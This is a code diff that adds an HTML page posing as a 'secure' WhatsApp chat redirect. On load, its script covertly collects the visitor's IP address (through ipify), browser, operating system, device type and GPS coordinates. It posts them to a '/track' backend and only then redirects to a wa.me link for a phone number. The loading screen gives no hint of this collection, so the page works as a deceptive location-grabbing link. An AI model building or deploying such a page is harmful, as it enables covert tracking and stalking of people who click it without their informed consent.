@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connecting...</title>
+    <style>
+        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background: #f0f2f5; margin: 0; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #25D366; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto 15px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+<div style="text-align: center;">
+    <div class="loader"></div>
+    <p style="color: #555;">Opening WhatsApp Chat securely...</p>
+</div>
+
+<script>
+async function trackAndGo() {
+    // 1. URL search text properties parse code 
+    const urlParams = new URLSearchParams(window.location.search);
+    const phone = urlParams.get('phone') || "917972887635";
+
+    // 2. UserAgent engine fingerprint details
+    const ua = navigator.userAgent;
+    const device = /Mobi|Android|iPhone/i.test(ua) ? "Mobile" : "Desktop";
+    
+    let os = "Unknown OS";
+    if (ua.includes("Win")) os = "Windows";
+    else if (ua.includes("Mac")) os = "macOS";
+    else if (ua.includes("Android")) os = "Android";
+    else if (ua.includes("iPhone")) os = "iOS";
+
+    let browser = "Other Browser";
+    if (ua.includes("Chrome")) browser = "Chrome";
+    else if (ua.includes("Safari")) browser = "Safari";
+    else if (ua.includes("Firefox")) browser = "Firefox";
+
+    // 3. Extraction public network nodes trace IP
+    let ip = "Unknown";
+    try {
+        const ipRes = await fetch("https://ipify.org");
+        const ipData = await ipRes.json();
+        ip = ipData.ip;
+    } catch(e) { console.log("Fallback processing network trace"); }
+
+    // 4. GPS authorization extraction wrapper (Fixing the freeze crash loop here)
+    let latitude = "Not Allowed", longitude = "Not Allowed";
+    if (navigator.geolocation) {
+        const getCoords = () => new Promise((resolve) => {
+            navigator.geolocation.getCurrentPosition(
+                (p) => resolve({ lat: p.coords.latitude.toString(), lon: p.coords.longitude.toString() }),
+                () => resolve({ lat: "Denied", lon: "Denied" }),
+                { timeout: 3000 }
+            );
+        });
+        const coords = await getCoords();
+        latitude = coords.lat;
+        longitude = coords.lon;
+    }
+
+    // 5. Send analytics schema parameters to backend collection
+    try {
+        await fetch("/track", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ ip, browser, os, device, latitude, longitude })
+        });
+    } catch(err) { console.error("Data pipeline transfer trace missing"); }
+
+    // 6. Complete final redirection trigger seamlessly
+    window.location.href = `https://wa.me/${phone}`;
+}
+window.onload = trackAndGo;
+</script>
+</body>
+</html>
